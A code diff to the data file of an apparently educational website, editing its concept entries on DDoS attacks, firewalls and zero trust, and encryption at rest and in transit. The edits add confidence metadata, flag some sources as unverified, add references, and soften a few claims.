+    { t: 'Malware — Wikipedia', u: 'https://en.wikipedia.org/wiki/Malware', k: 'wiki', unverified: true },
+    { t: 'CERT-In (Indian Computer Emergency Response Team)', u: 'https://www.cert-in.org.in/', k: 'gov', unverified: true },
+    { t: 'Ransomware attack forces AIIMS Delhi into manual mode — Healthcare IT News', u: 'https://www.healthcareitnews.com/news/asia/aiims-delhi-turns-manual-following-ransomware-attack', k: 'news' },
+    { t: 'New regulations in India require orgs to report cyber incidents within 6 hours — Dark Reading', u: 'https://www.darkreading.com/cyberattacks-data-breaches/new-regulations-give-indian-orgs-6-hours-to-report-cyber-incidents', k: 'news' }
   ]
 },
 {
   id: 'ddos-attacks',
+  confidence: 'medium', checked: '2026-12',
   title: 'DDoS attacks',
   category: 'security',
   summary: 'A distributed denial-of-service (DDoS) attack floods a service with traffic from many machines at once so real users cannot get through. Defence relies on huge spare capacity, filtering and spreading load across the globe.',
@@ -371,23 +396,25 @@ window.SITE.concepts.push(
     'Defences: **scrubbing** services and large CDNs with enough capacity to absorb terabits per second, **anycast** to spread attack traffic across many locations, **rate limiting**, SYN cookies, filtering and **web application firewalls**, challenges (CAPTCHAs) for suspicious clients, and coordination with upstream ISPs. Network operators reduce amplification by filtering spoofed source addresses (BCP 38) and closing open resolvers.',
     'Why it matters: DDoS attacks are used for extortion, protest, distraction during other intrusions, and disruption of games, banks and government sites. Any public-facing service should assume it may be targeted and know in advance how it will absorb or deflect an attack.'
   ],
-  example: 'An attacker sends 1 Gbps of small DNS queries with the victim’s IP forged as the source to thousands of open resolvers. Each reply is up to around 50 times larger, so the victim receives tens of gigabits per second of unsolicited DNS responses — more than its links can carry.',
+  example: 'An attacker sends 1 Gbps of small DNS queries with the victim’s IP forged as the source to thousands of open resolvers. Each reply can be many times larger, so the victim receives tens of gigabits per second of unsolicited DNS responses — more than its links can carry.',
   tags: ['security', 'ddos', 'availability'],
   related: ['cdns', 'udp', 'firewalls-and-zero-trust', 'load-balancing', 'routing-and-bgp'],
   sources: [
-    { t: 'Denial-of-service attack — Wikipedia', u: 'https://en.wikipedia.org/wiki/Denial-of-service_attack', k: 'wiki' },
-    { t: 'Mirai (malware) — Wikipedia', u: 'https://en.wikipedia.org/wiki/Mirai_(malware)', k: 'wiki' }
+    { t: 'Denial-of-service attack — Wikipedia', u: 'https://en.wikipedia.org/wiki/Denial-of-service_attack', k: 'wiki', unverified: true },
+    { t: 'Mirai (malware) — Wikipedia', u: 'https://en.wikipedia.org/wiki/Mirai_(malware)', k: 'wiki', unverified: true },
+    { t: 'Mirai FAQ: when IoT attacks — Rapid7', u: 'https://blog.rapid7.com/2016/10/25/mirai-faq-when-iot-attacks/', k: 'reference' }
   ]
 },
 {
   id: 'firewalls-and-zero-trust',
+  confidence: 'medium', checked: '2026-12',
   title: 'Firewalls and zero trust',
   category: 'security',
   summary: 'A firewall filters network traffic according to rules. The traditional “castle and moat” model trusted everything inside the network; zero trust assumes nothing is trusted by default and checks every request based on identity, device and context.',
   body: [
     'A gated housing society has a guard at the gate checking who enters. Once inside, though, you can walk to any flat. That is the traditional **perimeter** model of network security: a strong **firewall** at the edge and a soft, trusting interior. **Zero trust** is more like an office where every door needs your badge, every time.',
     'A **firewall** inspects traffic and allows or blocks it by rules. **Packet-filtering** firewalls look at IP addresses, ports and protocols (“allow TCP 443 from anywhere to the web server; deny everything else”). **Stateful** firewalls remember connections, so replies to outgoing requests are allowed automatically. **Next-generation firewalls** and **web application firewalls (WAFs)** look deeper, at applications, users and HTTP content. Firewalls exist on network edges, on each computer (Windows Defender Firewall, `iptables`/`nftables` on Linux) and in the cloud as **security groups**.',
-    'The perimeter model broke down as work moved to laptops, phones, home networks and cloud services, and as attackers learned to get inside — through phishing or a VPN password — and then move **laterally** across a flat internal network. **Zero trust** (the term popularised by Forrester analyst John Kindervag around 2010; Google’s BeyondCorp was an influential implementation) assumes the network is hostile everywhere.',
+    'The perimeter model broke down as work moved to laptops, phones, home networks and cloud services, and as attackers learned to get inside — through phishing or a VPN password — and then move **laterally** across a flat internal network. **Zero trust** (an idea popularised in the early 2010s; Google’s BeyondCorp was an influential implementation) assumes the network is hostile everywhere.',
     'Zero-trust principles, as set out in NIST SP 800-207 (2020): authenticate and authorise **every request**, not just once at the VPN; use strong identity with **MFA**; check **device health**; grant **least-privilege**, short-lived access to specific applications rather than whole networks; **segment** systems (micro-segmentation) so a breach in one place cannot spread; and log and monitor everything. VPNs are increasingly replaced by identity-aware proxies.',
     'Why it matters: firewalls remain essential hygiene — closing unneeded ports stops a huge amount of opportunistic attack traffic — but they are not enough on their own. Zero trust is how modern organisations limit the damage when, not if, one account or device is compromised.'
   ],
@@ -395,13 +422,14 @@ window.SITE.concepts.push(
   tags: ['security', 'network-security', 'zero-trust'],
   related: ['nat', 'ports-and-sockets', 'authentication-vs-authorisation', 'ddos-attacks', 'ransomware-and-malware'],
   sources: [
-    { t: 'Firewall (computing) — Wikipedia', u: 'https://en.wikipedia.org/wiki/Firewall_(computing)', k: 'wiki' },
+    { t: 'Firewall (computing) — Wikipedia', u: 'https://en.wikipedia.org/wiki/Firewall_(computing)', k: 'wiki', unverified: true },
     { t: 'NIST SP 800-207: Zero Trust Architecture', u: 'https://csrc.nist.gov/pubs/sp/800/207/final', k: 'gov' },
-    { t: 'Zero trust security model — Wikipedia', u: 'https://en.wikipedia.org/wiki/Zero_trust_security_model', k: 'wiki' }
+    { t: 'Zero trust security model — Wikipedia', u: 'https://en.wikipedia.org/wiki/Zero_trust_security_model', k: 'wiki', unverified: true }
   ]
 },
 {
   id: 'encryption-at-rest-and-in-transit',
+  confidence: 'medium', checked: '2026-12',
   title: 'Encryption at rest and in transit (and end-to-end)',
   category: 'security',
   summary: 'Encryption in transit protects data while it moves across networks; encryption at rest protects it where it is stored. End-to-end encryption goes further, so that even the service provider in the middle cannot read it.',
@@ -416,9 +444,10 @@ window.SITE.concepts.push(
   tags: ['security', 'encryption', 'privacy'],
   related: ['tls', 'symmetric-encryption', 'public-key-cryptography', 'file-systems', 'cloud-service-models'],
   sources: [
-    { t: 'Encryption — Wikipedia', u: 'https://en.wikipedia.org/wiki/Encryption', k: 'wiki' },
-    { t: 'End-to-end encryption — Wikipedia', u: 'https://en.wikipedia.org/wiki/End-to-end_encryption', k: 'wiki' },
-    { t: 'Data at rest — Wikipedia', u: 'https://en.wikipedia.org/wiki/Data_at_rest', k: 'wiki' }
+    { t: 'Encryption — Wikipedia', u: 'https://en.wikipedia.org/wiki/Encryption', k: 'wiki', unverified: true },
+    { t: 'End-to-end encryption — Wikipedia', u: 'https://en.wikipedia.org/wiki/End-to-end_encryption', k: 'wiki', unverified: true },
+    { t: 'Data at rest — Wikipedia', u: 'https://en.wikipedia.org/wiki/Data_at_rest', k: 'wiki', unverified: true },
+    { t: 'DSCI: reasonable security safeguards under the DPDP Act', u: 'https://www.dsci.in/files/content/documents/2025/reasonable-security-safeguards.pdf', k: 'reference' }
   ]
 }
 );
